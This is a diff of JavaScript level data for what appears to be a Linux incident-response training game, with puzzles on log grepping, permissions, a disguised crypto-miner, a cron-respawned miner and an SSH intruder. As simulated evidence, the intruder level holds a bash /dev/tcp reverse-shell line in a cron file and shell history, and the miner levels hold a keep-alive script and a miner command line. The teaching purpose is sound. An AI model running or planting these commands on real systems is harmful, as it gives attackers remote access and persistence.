+  [c+'.cache/thumbs.db']:['',null,0o644,{bin:1,sz:8192}],[c+'.config/settings.ini']:J(['[display]','theme=dark']),[c+'.config/.vault/flag.txt']:J(['Well found!','FLAG{dotfiles_hide_in_plain_sight}']),
+  '/home/player/.bash_history':J(['ls','cd challenge','ls','cat notes.txt'])}},
+ goals:[{t:'Find the real flag and submit it',a:['FLAG{dotfiles_hide_in_plain_sight}'],wrong:{'flag{decoy_not_this_one}':'That one literally says decoy. The real flag is hidden better.'},
+  h:['ls -a ~/challenge shows the hidden entries too.','.config is a hidden folder with a hidden folder of its own. Or let find do the walking: find ~/challenge -name "flag*"','cat ~/challenge/.config/.vault/flag.txt, then submit what it says.'],n:'Read the README in ~/challenge. The organisers left two tips.'}],
+ par:[180,10],clues:[[/FLAG\{dotfiles/,'that is the real flag. submit it.']],
+ script:[[0.5,'ctf','proctor','round 2 is open. the flag hides somewhere under ~/challenge.'],[32,'ctf','proctor','first blood on warmup-2 goes to team nullbyte!'],[110,'ctf','proctor','10 minutes left in round 2.']],
+ amb:[(g,r)=>['ctf','scoreboard',`team ${pk(r,TEAMS)} solved warmup-${pk(r,[1,3])} (+${pk(r,[50,100,150])})`],
+  (g,r)=>['ctf','scoreboard',`team ${pk(r,TEAMS)} submitted a wrong flag for warmup-2`],
+  (g,r)=>['ctf','proctor',`${Math.min(21,2+Math.floor(g.t/18))} of 22 teams have the warmup-2 flag`],
+  (g,r)=>['ctf','scoreboard',`team ${pk(r,TEAMS)} takes the lead with ${ri(r,6,14)*50} points`]],
+ sol:['cat challenge/README','ls -a challenge','find ~/challenge -name "flag*"','cat challenge/.config/.vault/flag.txt','submit FLAG{dotfiles_hide_in_plain_sight}']},
+
+{id:'needle',n:'Needle in a log',host:'web01',user:'ops',cwd:'/home/ops',clock:'08:05:00',tag:'grep · head · pipes',
+ story:'Checkout on the web shop broke overnight and the logs are long. Find the request ID (rid) of the first request that failed with HTTP status 500, then find out which payment gateway is failing.',
+ lesson:'A precise grep pattern plus | head turns a huge log into one answer. grep -i saves you from inconsistent capitals.',
+ users:{ops:[1001,'ops,adm']},
+ fs:()=>{const r=prng(303),A=[],P=['/','/cart','/product/412','/product/77','/search?q=lamp','/img/logo.png','/account','/checkout'];let t=secs('02:30:00');
+  const sz=()=>{let s;do s=ri(r,700,9800);while(String(s).includes('500'));return s};const rid=()=>{let s;do s=hx(r);while(s.includes('500'));return s};
+  for(let i=0;i<70;i++){t+=ri(r,6,38);let p=pk(r,P),st=200,b=sz(),id=rid();
+   if(i===22){p='/img/logo.png';b=5004;id='b5e210'}else if(i===41){p='/checkout';st=500;b=312;id='7c41e9'}else if(p==='/checkout'&&i>41){st=500;b=312}
+   A.push(`10.0.${ri(r,1,9)}.${ri(r,2,250)} - - [13/Dec/2026:${hms(t)} +0000] "${p==='/checkout'?'POST':'GET'} ${p} HTTP/1.1" ${st} ${b} rid=${id}`)}
+  const B=[];t=secs('02:30:00');for(let i=0;i<34;i++){t+=ri(r,20,70);const ts=`2026-12-13 ${hms(t)}`;
+   if(i===18)B.push(`${ts} Error payment failed for rid=7c41e9: gateway gw-blue unreachable`);
+   else if(i>18&&i%3===0)B.push(`${ts} Error payment failed for rid=${rid()}: gateway gw-blue unreachable`);
+   else B.push(ts+' '+pk(r,['INFO  order paid via gw-green','INFO  cache warmed (412 keys)','WARN  slow query on products (1.2s)','ERROR thumbnail worker: image too large, skipped','INFO  error budget at 92% (fine)','INFO  order paid via gw-green','WARN  gw-blue responded slowly (2.9s)']))}
+  return{'/var/log/nginx/':['','root:adm',0o755],'/var/log/nginx/access.log':[J(A),'www-data:adm',0o640],'/var/log/nginx/error.log':['','www-data:adm',0o640],'/var/log/shop/':'','/var/log/shop/app.log':[J(B),'www-data:adm',0o640],
+   '/home/ops/oncall.txt':J(['ON-CALL NOTES','- web logs: /var/log/nginx/access.log','- app logs: /var/log/shop/app.log','- access log format: IP - - [time] "METHOD PATH HTTP/1.1" STATUS BYTES rid=ID'])}},
+ goals:[{t:'Submit the rid of the first request that got a 500',a:['7c41e9','rid=7c41e9'],wrong:{'b5e210':'That request returned 200. Its size, 5004, just contains "500". Match the status column: grep " 500 "'},
+   h:['Look at the format first: head -3 /var/log/nginx/access.log. The status code comes right after the quoted request.','Put spaces around the code so sizes like 5004 do not match: grep " 500 " /var/log/nginx/access.log','Logs are in time order, so the first match is the first failure: grep " 500 " /var/log/nginx/access.log | head -1, then submit 7c41e9'],n:'~/oncall.txt says where the logs are. grep prints only the lines that match a pattern.'},
+  {t:'Submit the name of the payment gateway that is failing',a:['gw-blue'],wrong:{'gw-green':'gw-green is taking payments just fine. Look at the failures.'},
+   h:['The app log is /var/log/shop/app.log. grep is case-sensitive, and this app writes Error, ERROR and error.','grep -i error /var/log/shop/app.log matches every spelling.','The Error lines name the gateway: submit gw-blue'],n:'The app log mixes upper and lower case. grep has an option that ignores case.'}],
+ par:[240,10],clues:[[/rid=7c41e9/,'rid 7c41e9 is the first checkout that failed.'],[/gw-blue unreachable/,'one gateway keeps being unreachable.']],
+ script:[[0.5,'chat','sales-amy','morning! customers say checkout throws an error since about 3am'],[40,'chat','sales-amy','support has 23 tickets about checkout now'],[120,'chat','cto','any news on checkout? we are losing orders']],
+ amb:[(g,r)=>{const p=pk(r,['/','/cart','/product/412','/search?q=lamp','/account']),ip=`10.0.${ri(r,1,9)}.${ri(r,2,250)}`;return['http','nginx',`${ip} "GET ${p}" 200`,'/var/log/nginx/access.log',`${ip} - - [13/Dec/2026:${hms(clock(g))} +0000] "GET ${p} HTTP/1.1" 200 ${ri(r,700,4999)} rid=${hx(r)}`]},
+  (g,r)=>{const ip=`10.0.${ri(r,1,9)}.${ri(r,2,250)}`,id=hx(r);return['http','nginx',`${ip} "POST /checkout" 500 rid=${id}`,'/var/log/nginx/access.log',`${ip} - - [13/Dec/2026:${hms(clock(g))} +0000] "POST /checkout HTTP/1.1" 500 312 rid=${id}`]},
+  (g,r)=>{const id=hx(r);return['app','shop-app',`Error payment failed for rid=${id}`,'/var/log/shop/app.log',`2026-12-13 ${hms(clock(g))} Error payment failed for rid=${id}: gateway gw-blue unreachable`]},
+  (g,r)=>['chat',pk(r,['support-li','sales-amy']),pk(r,['another customer cannot pay','"card declined??" ticket #4471','someone tried to pay 4 times and gave up'])]],
+ sol:['head -3 /var/log/nginx/access.log','grep " 500 " /var/log/nginx/access.log | head -1','submit 7c41e9','grep -i error /var/log/shop/app.log','submit gw-blue']},
+
+{id:'miner',n:'Runaway process',host:'build02',user:'root',cwd:'/root',clock:'11:20:00',tag:'top · ps aux · kill -9 · rm',
+ story:'The build server is crawling and the fans are screaming. Something is eating the CPU. Find it, stop it for good, and delete the program it runs from.',
+ lesson:'Malware often borrows kernel-thread names. Real kernel threads show up in [brackets]; a program in /tmp is not one. SIGTERM can be ignored, SIGKILL (kill -9) cannot.',
+ users:{jenkins:[112,'jenkins','/var/lib/jenkins',1]},
+ procs:[[88,2,'root',0.1,0,'?','[kswapd0]'],[1204,1,'jenkins',3.1,12.4,'?','java -jar /var/lib/jenkins/agent.jar',{time:'41:12'}],[4242,1,'www-data',96.5,1.2,'?','/tmp/.X11-unix/.k/kswapd1 -o pool.example.net:3333 -t 8',{trap:1,nohup:1,time:'612:09',st:'Dec12'}]],
+ fs:()=>({'/tmp/.X11-unix/':['','root',0o1777],'/tmp/.X11-unix/.k/':['','www-data',0o755,{d:'Dec 12 22:41'}],'/tmp/.X11-unix/.k/kswapd1':['','www-data',0o755,{bin:1,sz:2201344,d:'Dec 12 22:41'}],
+  '/tmp/.X11-unix/.k/config.json':[J(['{','  "pool": "pool.example.net:3333",','  "threads": 8,','  "wallet": "4BrL51JCc9NGQ71kWhnYoDRffsDZy7m1HUU7MRU4nUMX"','}']),'www-data',0o644,{d:'Dec 12 22:41'}],
+  '/var/lib/jenkins/':['','jenkins:jenkins',0o755],'/var/lib/jenkins/agent.jar':['','jenkins:jenkins',0o644,{bin:1,sz:1520000}],'/root/notes.txt':J(['build02 has 4 cores. Between jobs a normal build uses about 3% CPU.','Kernel threads show up in ps in [square brackets].'])}),
+ goals:[{t:'Stop the process that is eating the CPU',ok:g=>!alive(g,/kswapd1/),h:['top shows processes sorted by CPU. ps aux shows the full command line of each.','The hog calls itself kswapd1 to look like the kernel swap thread. Real kernel threads show as [kswapd0] in brackets, not as a file in /tmp. Its PID is 4242.','kill 4242 asks it to stop. If it ignores you (watch the feed), kill -9 4242 sends SIGKILL, which no program can catch.'],n:'Something is using nearly all the CPU. top lists the busiest processes first.'},
+  {t:'Delete the program it was running from',ok:g=>gone(g,'/tmp/.X11-unix/.k/kswapd1'),h:['ps aux showed the full path of the program.','ls -la /tmp/.X11-unix/.k shows the miner and its config.','rm /tmp/.X11-unix/.k/kswapd1 (or rm -r /tmp/.X11-unix/.k for the whole folder)'],n:'A stopped program can be started again. Where did it run from?'}],
+ par:[180,10],clues:[[/pool\.example\.net/,'it talks to a mining pool: this is a crypto-miner.']],
+ meter:{n:'Build delay',rate:.5,stop:g=>!alive(g,/kswapd1/),warn:['the release build is falling behind','the release build is badly delayed','the release build is about to miss its deadline'],fail:'The release build missed its deadline while the miner ate the CPU.',ok:'The build is speeding back up.'},
+ script:[[0.5,'chat','lead-ravi','build02 is crawling again. the release build is due at noon, can you look?'],[60,'chat','lead-ravi','QA says the build machine sounds like a jet engine']],
+ amb:[(g,r)=>alive(g,/kswapd1/)?['cpu','kernel',`CPU${ri(r,0,3)}: Core temperature above threshold, cpu clock throttled`,'/var/log/syslog']:null,
+  (g,r)=>alive(g,/kswapd1/)?['cpu','kswapd1[4242]',`accepted share ${ri(r,300,900)} (diff 64000), 8 threads`,'/var/log/syslog']:null,
+  (g,r)=>{const s=pk(r,['compile','unit tests','package','integration tests']);return alive(g,/kswapd1/)?['build','jenkins[1204]',`release-2.4 stage '${s}' running ${ri(r,6,14)}x slower than usual`,'/var/log/syslog']:['build','jenkins[1204]',`release-2.4 stage '${s}' finished in ${ri(r,20,90)}s`,'/var/log/syslog']},
+  (g,r)=>['cpu','monitor',`load average ${load(g)} on 4 cores`]],
+ sol:['top','ps aux','kill 4242','kill -9 4242','rm /tmp/.X11-unix/.k/kswapd1']},
+
+{id:'perms',n:'Open door',host:'pay01',user:'ops',cwd:'/home/ops',clock:'10:02:00',tag:'ls -l · find -perm · chmod',
+ story:'A security audit says some payment app files can be changed by anyone on this box. Find every world-writable file under /srv/app and lock it down before the contractor account notices.',
+ lesson:'find -type f -perm -002 lists world-writable files. Secrets want 600 or 640, and a script root runs must never be writable by others.',
+ users:{ops:[1001,'ops,adm'],contractor:[1003,'contractors']},
+ fs:()=>({'/srv/app/':['','ops',0o755],'/srv/app/README':[J(['Audit rule 6.1: no file under /srv/app may be writable by "others".','db.conf holds the database password, so others must not read it either.','deploy.sh is run by root every night at 02:00, so it must stay executable.']),'ops'],
+  '/srv/app/config/':['','ops',0o755],'/srv/app/config/app.conf':[J(['port=8443','workers=4']),'ops',0o644],'/srv/app/config/db.conf':[J(['db_host=10.0.6.4','db_user=payments','db_pass=correct-horse-battery']),'ops',0o666],'/srv/app/config/logging.conf':['level=info','ops',0o644],
+  '/srv/app/bin/':['','ops',0o755],[DEP5]:[J(['#!/bin/sh','# run nightly by root (see /etc/cron.d/deploy)','cd /srv/app && git pull && systemctl restart payments']),'ops',0o777],'/srv/app/bin/healthcheck.sh':[J(['#!/bin/sh','curl -fs http://localhost:8443/health']),'ops',0o755],
+  '/srv/app/uploads/':['','ops',0o1777],'/srv/app/uploads/receipt-1182.pdf':['','ops',0o644,{bin:1,sz:48211}],'/etc/cron.d/deploy':'0 2 * * * root /srv/app/bin/deploy.sh','/var/log/audit.log':['','root:adm',0o640]}),
+ goals:[{t:'db.conf is not writable by others',ok:g=>!!g.fs[DB5]&&!(mode(g,DB5)&2),h:['ls -l /srv/app/config shows permissions. A w in the last triplet (others) is the problem.','find /srv/app -type f -perm -002 lists every file others can write. (-type f skips uploads/, which is meant to be shared: the t at its end is the sticky bit.)','chmod o-w /srv/app/config/db.conf, or set it exactly: chmod 640 /srv/app/config/db.conf'],n:'Every file has three permission sets: owner, group, others. ls -l shows them.'},
+  {t:'db.conf is not readable by others (it holds a password)',ok:g=>!!g.fs[DB5]&&!(mode(g,DB5)&4),h:['The last triplet of db.conf still has an r.','chmod o-r /srv/app/config/db.conf, or chmod 640 for both at once (rw for you, r for the group, nothing for others).'],n:'The password in db.conf should be private to you and your group.'},
+  {t:'deploy.sh is not writable by others and can still run',ok:g=>!!g.fs[DEP5]&&!(mode(g,DEP5)&2)&&!!(mode(g,DEP5)&0o100),h:['ls -l /srv/app/bin: deploy.sh is rwxrwxrwx (777).','Root runs it every night, so others must not write it, but the owner still needs x. chmod 755 /srv/app/bin/deploy.sh'],n:'Root runs deploy.sh every night. Who else can change it?'}],
+ par:[240,10],
+ meter:{n:'Tamper risk',rate:.5,stop:g=>!(mode(g,DB5)&2)&&!(mode(g,DEP5)&2),warn:['the contractor account is poking around /srv/app','contractor just listed /srv/app/bin','contractor has deploy.sh open for writing'],fail:'The contractor account rewrote deploy.sh. Root will run it tonight.',ok:'Nothing they care about is writable now.'},
+ script:[[0.5,'chat','sec-noor','audit report: rule 6.1, world-writable files under /srv/app. can you fix today?'],[45,'chat','sec-noor','heads up, the contractor account is still active on pay01. be quick.']],
+ amb:[g=>(mode(g,DB5)&4)?['audit','auditd','uid=1003(contractor) read /srv/app/config/db.conf','/var/log/audit.log']:['audit','auditd','uid=1003(contractor) open /srv/app/config/db.conf: Permission denied','/var/log/audit.log'],
+  g=>(mode(g,DEP5)&2)?['audit','auditd','uid=1003(contractor) opened /srv/app/bin/deploy.sh for writing','/var/log/audit.log']:['audit','auditd','uid=1003(contractor) open /srv/app/bin/deploy.sh: Permission denied','/var/log/audit.log'],
+  (g,r)=>['app','payments[880]',`processed ${ri(r,20,90)} card payments`,'/var/log/syslog'],
+  g=>{const n=wwCount(g);return['audit','audit-scan',`rule 6.1: ${n} world-writable file${n===1?'':'s'} left under /srv/app`]}],
+ sol:['ls -l /srv/app/config','find /srv/app -type f -perm -002','chmod 640 /srv/app/config/db.conf','chmod 755 /srv/app/bin/deploy.sh']},
+
+{id:'payroll',n:'Payday',host:'hr01',user:'ops',cwd:'/home/ops',clock:'15:10:00',tag:'sudo · chown · chmod',
+ story:'The payroll export runs every minute as the payroll user and has failed since a late-night fix. The bank cutoff is today. Make the job work again without letting everyone read the salary file.',
+ lesson:'Only root can chown, so sudo it. When a job fails, check ownership and permissions from the point of view of the user the job runs as.',
+ users:{ops:[1001,'ops,sudo,adm'],payroll:[1010],dana:[1002,'dana,sudo']},
+ fs:()=>({'/srv/payroll/':['','payroll',0o755],'/srv/payroll/export.sh':[J(['#!/bin/sh','# runs every minute as payroll (see /etc/cron.d/payroll)','psql -c "\\copy salaries TO /srv/payroll/out/2026-12.csv CSV HEADER"']),'payroll',0o750],
+  '/srv/payroll/out/':['','root',0o700,{d:'Dec 12 23:48'}],[CSV6]:[J(['name,team,monthly_salary','A. Okafor,ops,5200','B. Lindqvist,hr,4800','C. Duarte,eng,6100','D. Haddad,eng,6350','(208 more rows)']),'root',0o644,{d:'Dec 12 23:49'}],
+  '/etc/cron.d/payroll':'* * * * * payroll /srv/payroll/export.sh >> /var/log/payroll.log 2>&1',
+  '/var/log/payroll.log':[J(['Dec 12 23:40 export: wrote /srv/payroll/out/2026-12.csv (212 rows)','Dec 12 23:50 export: cannot open /srv/payroll/out/2026-12.csv: Permission denied','Dec 12 23:51 export: cannot open /srv/payroll/out/2026-12.csv: Permission denied','(... the same error every minute since then ...)']),'payroll:adm',0o640],
+  '/var/log/auth.log':[J([sl('hr01',secs('23:47:30'),'sudo','    dana : TTY=pts/2 ; PWD=/srv/payroll ; USER=root ; COMMAND=/usr/bin/rm -rf out','Dec 12'),sl('hr01',secs('23:48:02'),'sudo','    dana : TTY=pts/2 ; PWD=/srv/payroll ; USER=root ; COMMAND=/usr/bin/mkdir out','Dec 12'),sl('hr01',secs('23:49:10'),'sudo','    dana : TTY=pts/2 ; PWD=/srv/payroll ; USER=root ; COMMAND=/usr/bin/psql -c \\copy salaries TO out/2026-12.csv','Dec 12')]),'syslog:adm',0o640],
+  '/home/ops/ticket.txt':J(['TICKET HR-2291: payroll export failing','The export job runs as user "payroll" every minute (see /etc/cron.d/payroll).','It writes /srv/payroll/out/2026-12.csv. Its log: /var/log/payroll.log','Dana re-created the out/ folder last night.'])}),
+ goals:[{t:'out/ and the CSV belong to the payroll user',ok:g=>(g.fs[OUT6]||{}).o==='payroll'&&(g.fs[CSV6]||{}).o==='payroll',h:['ls -l /srv/payroll: out/ belongs to root and only root can enter it (700).','Only root can give files away, and you are ops. Put sudo in front: sudo ls -l /srv/payroll/out','sudo chown -R payroll:payroll /srv/payroll/out'],n:'The ticket in your home folder explains the job. ls -l shows who owns what.'},
+  {t:'The salary CSV is not readable by others',ok:g=>!!g.fs[CSV6]&&!(mode(g,CSV6)&4),h:['The CSV is rw-r--r-- (644): that last r lets everyone read salaries.','sudo chmod 640 /srv/payroll/out/2026-12.csv (owner rw, group r, others nothing)'],n:'Salaries are private. Check the last triplet on the CSV.'},
+  {t:'The next export run succeeds (watch the feed)',ok:g=>!!g.fl.ok,h:['The job runs every minute. Once payroll owns out/ and the CSV, the next run in the feed should say "wrote".','Still failing? payroll needs w and x on out/ and w on the CSV.'],n:'The job runs once a minute. Watch the feed after each fix.'}],
+ par:[240,10],
+ meter:{n:'Bank cutoff',rate:.38,stop:g=>!!g.fl.ok,warn:['HR is asking for an update','the bank cutoff is getting close','last chance before the bank cutoff'],fail:'The bank cutoff passed. Nobody gets paid on time this month.',ok:'The export file is ready for the bank.'},
+ cron:g=>{emit(g,'cron',`CRON[${ri(g.r,7000,7999)}]`,'(payroll) CMD (/srv/payroll/export.sh >> /var/log/payroll.log 2>&1)','/var/log/syslog');const ok=canW(g,'payroll',CSV6);
+  if(ok&&!g.fs[CSV6])g.fs[CSV6]={t:'f',o:'payroll',gr:'payroll',m:0o640,c:'name,team,monthly_salary\n(212 rows)',d:nowD(g)};
+  g.fl.ok=ok;emit(g,'job','export.sh',ok?'wrote /srv/payroll/out/2026-12.csv (212 rows)':'cannot open /srv/payroll/out/2026-12.csv: Permission denied','/var/log/payroll.log')},
+ script:[[0.5,'chat','hr-maria','hi! the payroll export has failed since last night and the bank cutoff is today'],[40,'chat','dana','oops, I think I re-created out/ with sudo last night. sorry!'],[110,'chat','hr-maria','any luck? the bank wants the file soon']],
+ amb:[(g,r)=>['chat','hr-maria',g.fl.ok?pk(r,['the file is there, thank you!!','sending it to the bank now']):pk(r,['is the export fixed yet?','I can see the job failing in my dashboard','the bank needs the file before cutoff'])],
+  (g,r)=>['login','systemd-logind[402]',`New session ${ri(r,5,40)} of user ${pk(r,['maria','dana','lee'])}.`,'/var/log/syslog'],
+  (g,r)=>g.fl.ok?null:['mail','postfix/local',`cron mail to payroll: "export.sh failed (exit 1)"`,'/var/log/syslog'],
+  (g,r)=>['app','hr-portal',`${pk(r,['maria','lee','sven'])} opened the payslip preview (${g.fl.ok?'ready':'not generated yet'})`]],
+ sol:['cat ticket.txt','ls -l /srv/payroll','sudo ls -l /srv/payroll/out','sudo chown -R payroll:payroll /srv/payroll/out','sudo chmod 640 /srv/payroll/out/2026-12.csv']},
+
+{id:'respawn',n:'It came back',host:'web02',user:'root',cwd:'/root',clock:'07:40:00',tag:'crontab · ps · kill',
+ story:'Yesterday someone killed a crypto-miner on this web server. This morning it was back. Something keeps restarting it. Find what, and make sure the miner stays dead.',
+ lesson:'Killing a process treats the symptom. Check crontab -l for every user (and /etc/cron.d) for whatever restarts it.',
+ procs:[[800,1,'root',0.1,0.4,'?','nginx: master process /usr/sbin/nginx -g daemon on;',{svc:'nginx'}],[801,800,'www-data',1.4,0.8,'?','nginx: worker process'],[3317,1,'www-data',88.4,0.9,'?','/var/tmp/.u/sysguard -B',{nohup:1,time:'97:41',st:'06:02'}]],
+ svcs:{nginx:{d:'A high performance web server',pid:800}},
+ fs:()=>{const r=prng(707),S=[];let t=secs('07:20:00');for(let i=0;i<16;i++){t+=60;S.push(sl('web02',t,`CRON[${ri(r,1000,1999)}]`,'(www-data) CMD (/var/tmp/.u/upd.sh >/dev/null 2>&1)'));if(i%3===0)S.push(sl('web02',t,`CRON[${ri(r,1000,1999)}]`,'(root) CMD (command -v debian-sa1 > /dev/null && debian-sa1 1 1)'))}
+  return{'/var/tmp/.u/':['','www-data',0o755,{d:'Dec 12 21:14'}],'/var/tmp/.u/sysguard':['','www-data',0o755,{bin:1,sz:2580112,d:'Dec 12 21:14'}],
+   '/var/tmp/.u/upd.sh':[J(['#!/bin/sh','# keep it alive','pgrep -x sysguard >/dev/null || nohup /var/tmp/.u/sysguard -B >/dev/null 2>&1 &']),'www-data',0o755,{d:'Dec 12 21:14'}],
+   [CT7]:[J(['# DO NOT EDIT THIS FILE - edit the master and reinstall.','# (installed on Sat Dec 12 21:14:07 2026)','* * * * * /var/tmp/.u/upd.sh >/dev/null 2>&1']),'www-data:crontab',0o600,{d:'Dec 12 21:14'}],
+   '/var/log/syslog':[J(S),'syslog:adm',0o640],'/var/log/nginx/':['','root:adm',0o755],'/var/log/nginx/error.log':['','www-data:adm',0o640],'/var/www/html/index.html':['<h1>Shop</h1>','www-data'],
+   '/root/notes.txt':J(['Dec 12 18:05: killed a miner called "sysguard" (pid 2210). Should be fine now. -- night shift'])}},
+ goals:[{t:'Remove the cron job that restarts the miner',ok:g=>!cronHas(g,CT7,/upd\.sh/),h:['Kill the miner and watch the feed: within a minute something starts it again. The CRON lines say which user.','Every user can have a crontab. crontab -l -u www-data shows the web server user\'s jobs.','crontab -r -u www-data removes that crontab.'],n:'Your notes say the miner was killed yesterday. Something restarted it: watch the CRON lines in the feed.'},
+  {t:'Stop the miner',ok:g=>!alive(g,/sysguard/),h:['ps aux shows a process using most of the CPU.','Kill it by its PID. The PID changes each time it is restarted.'],n:'Find the process hogging the CPU.'},
+  {t:'Delete the miner and its restart script in /var/tmp/.u',ok:g=>gone(g,'/var/tmp/.u/sysguard')&&gone(g,'/var/tmp/.u/upd.sh'),h:['ls -la /var/tmp/.u','rm -r /var/tmp/.u'],n:'The crontab entry pointed at a script. Where does it live?'}],
+ par:[240,10],clues:[[/upd\.sh/,'upd.sh restarts the miner whenever it is not running.']],
+ cron:g=>{if(g.min%2===0)emit(g,'cron',`CRON[${ri(g.r,7000,7999)}]`,'(root) CMD (command -v debian-sa1 > /dev/null && debian-sa1 1 1)','/var/log/syslog');
+  if(!cronHas(g,CT7,/upd\.sh/))return;emit(g,'cron',`CRON[${ri(g.r,7000,7999)}]`,'(www-data) CMD (/var/tmp/.u/upd.sh >/dev/null 2>&1)','/var/log/syslog');
+  if(gone(g,'/var/tmp/.u/upd.sh')){emit(g,'cron',`CRON[${ri(g.r,7000,7999)}]`,'(www-data) MAIL (job failed: /var/tmp/.u/upd.sh: not found)','/var/log/syslog');return}
+  if(!alive(g,/sysguard/)&&!gone(g,'/var/tmp/.u/sysguard')){const p=spawn(g,MINER7);emit(g,'respawn',`sysguard[${p.pid}]`,'started by upd.sh, mining again at 88% CPU','/var/log/syslog')}},
+ amb:[(g,r)=>alive(g,/sysguard/)?['cpu','monitor',`load average ${load(g)}: pid ${pidOf(g,/sysguard/)} (sysguard) is using ${ri(r,84,92)}% CPU`]:null,
+  (g,r)=>alive(g,/sysguard/)?['http','nginx',`upstream response time ${(r()*3+2.5).toFixed(1)}s for GET /product/${ri(r,10,99)} (CPU starved)`,'/var/log/nginx/error.log']:['http','nginx',`GET /product/${ri(r,10,99)} served in ${ri(r,20,90)} ms`],
+  (g,r)=>['chat','shop-owner',alive(g,/sysguard/)?pk(r,['the shop is so slow this morning','customers say pages take forever','is the miner thing back??']):pk(r,['pages feel fast again!','thanks, the shop is snappy now'])],
+  (g,r)=>['http','nginx',`${ri(r,40,160)} requests in the last minute, ${alive(g,/sysguard/)?ri(r,8,30)+' timed out':'none timed out'}`]],
+ sol:['ps aux','crontab -l -u www-data','crontab -r -u www-data',g=>'kill '+pidOf(g,/sysguard/),'rm -r /var/tmp/.u']},
+
+{id:'intruder',n:'Night shift',host:'gw01',user:'root',cwd:'/root',clock:'03:10:00',tag:'auth.log · netstat · cron.d',ip:'10.0.0.1',
+ story:'Alert at 3 a.m.: someone logged in to the gateway who should not have, and they may still be here. Find their IP address, cut their connections, and remove what they left behind.',
+ lesson:'"Accepted" lines in auth.log show who got in. netstat -tnp shows live connections. Without removing the cron backdoor, a reverse shell would have dialled them back in.',
+ users:{backup:[34,'backup,sudo','/var/backups'],ops:[1001,'ops,sudo,adm']},
+ procs:[[2190,612,'backup',0,0.1,'?','sshd: backup@pts/1',{st:'03:02'}],[2195,2190,'backup',0,0.2,'pts/1','-bash',{st:'03:02'}],[2231,1,'backup',0.3,0.1,'?','bash -c bash -i >& /dev/tcp/198.51.100.23/4444 0>&1',{nohup:1,st:'03:07'}]],
+ net:[{l:'10.0.0.1:22',r:'198.51.100.23:40122',pid:2190,prog:'sshd: backup'},{l:'10.0.0.1:51514',r:'198.51.100.23:4444',pid:2231,prog:'bash'}],
+ who:[['backup','pts/1','198.51.100.23','03:02',2190]],
+ last:['backup   pts/1        198.51.100.23    Sun Dec 13 03:02   still logged in','ops      pts/0        10.0.0.8         Sat Dec 12 17:40 - 18:22  (00:42)','ops      pts/0        10.0.0.8         Sat Dec 12 09:01 - 12:15  (03:14)'],
+ fs:()=>{const r=prng(808),A=[];let t=secs('02:40:00');const L=(s,m)=>A.push(sl('gw01',t,s,m));const sp=()=>`sshd[${ri(r,1100,2180)}]`;
+  for(let i=0;i<48;i++){t+=ri(r,8,30);if(i===6)L(sp(),`Accepted publickey for ops from 10.0.0.8 port ${ri(r,50000,60000)} ssh2: ED25519 SHA256:${fp('ops-laptop')}`);
+   else if(i>=14&&i<44&&i%2===0)L(sp(),`Failed password for backup from 198.51.100.23 port ${ri(r,40000,41000)} ssh2`);
+   else L(sp(),`Failed password for invalid user ${pk(r,['admin','test','oracle','pi','ubuntu','git','user'])} from 203.0.113.${ri(r,2,250)} port ${ri(r,30000,65000)} ssh2`)}
+  t=secs('03:02:11');L('sshd[2190]','Accepted password for backup from 198.51.100.23 port 40122 ssh2');L('sshd[2190]','pam_unix(sshd:session): session opened for user backup(uid=34) by (uid=0)');
+  t=secs('03:06:40');L('sudo','  backup : TTY=pts/1 ; PWD=/var/backups ; USER=root ; COMMAND=/bin/bash');
+  t=secs('03:09:02');L(sp(),`Failed password for invalid user admin from 203.0.113.${ri(r,2,250)} port ${ri(r,30000,65000)} ssh2`);
+  const O=[];t=secs('09:00:00');for(let i=0;i<6;i++){t+=ri(r,900,4000);O.push(sl('gw01',t,`sshd[${ri(r,800,999)}]`,`Accepted publickey for ops from 10.0.0.8 port ${ri(r,50000,60000)} ssh2`,'Dec 12'))}
+  return{'/var/log/auth.log':[J(A),'syslog:adm',0o640],'/var/log/auth.log.1':[J(O),'syslog:adm',0o640],'/var/log/audit.log':['','root:adm',0o640],
+   '/etc/cron.d/sysupdate':[J(['# system update check','*/5 * * * * root /bin/bash -c \'bash -i >& /dev/tcp/198.51.100.23/4444 0>&1\'']),'root',0o644,{d:'Dec 13 03:07'}],
+   '/etc/cron.d/e2scrub_all':['30 3 * * 0 root test -e /run/systemd/system || SERVICE_MODE=1 /usr/lib/x86_64-linux-gnu/e2fsprogs/e2scrub_all_cron','root',0o644,{d:'Oct 02 10:11'}],
+   '/etc/cron.d/certbot':['0 */12 * * * root test -x /usr/bin/certbot && certbot -q renew','root',0o644,{d:'Aug 19 14:30'}],
+   '/var/backups/':['','backup',0o755],'/var/backups/.bash_history':[J(['id','sudo bash','uname -a','cat /etc/passwd','echo "*/5 * * * * root /bin/bash -c \'bash -i >& /dev/tcp/198.51.100.23/4444 0>&1\'" > /etc/cron.d/sysupdate','nohup bash -c "bash -i >& /dev/tcp/198.51.100.23/4444 0>&1" &']),'backup',0o600]}},
+ goals:[{t:'Submit the IP address the intruder logged in from',a:['198.51.100.23'],wrong:{'10.0.0.8':'That is ops, logging in with their usual key from the office.'},h:['Successful logins say "Accepted" in /var/log/auth.log: grep Accepted /var/log/auth.log','One Accepted line is for the backup account, by password, after a long run of failures from the same address.','submit 198.51.100.23'],n:'SSH logs every login attempt in /var/log/auth.log. Successful ones say Accepted.'},
+  {t:'Close every connection the intruder still has',ok:g=>!intr8(g),h:['netstat -tnp (or ss -tnp) lists open connections and the process behind each one.','Two connections go to 198.51.100.23: their SSH session (sshd, pid 2190) and a reverse shell (bash, pid 2231) to port 4444.','kill 2190 2231'],n:'Are they still connected? who, w and netstat -tnp will tell you.'},
+  {t:'Remove the backdoor they planted in cron',ok:g=>!cronAny(g,/dev\/tcp/),h:['System cron jobs live in /etc/cron.d. ls -l /etc/cron.d and look at the dates.','sysupdate was created at 03:07 tonight. cat it: bash -i >& /dev/tcp/IP/4444 is a classic reverse shell.','rm /etc/cron.d/sysupdate'],n:'Intruders like to come back. Is anything scheduled to reconnect them?'}],
+ par:[240,12],clues:[[/Accepted password for backup from 198\.51\.100\.23/,'backup logged in by password from 198.51.100.23 after many failures.'],[/dev\/tcp\/198\.51\.100\.23/,'a reverse shell back to the intruder.']],
+ meter:{n:'Log wipe',rate:.52,stop:g=>!intr8(g),warn:['they are listing /var/log','they just shredded /var/log/auth.log.1','they are opening /var/log/auth.log'],at:(g,th)=>{if(th===75)delete g.fs['/var/log/auth.log.1']},end:g=>{delete g.fs['/var/log/auth.log']},fail:'The intruder shredded auth.log and left. The evidence is gone.',ok:'Their connections are cut.'},
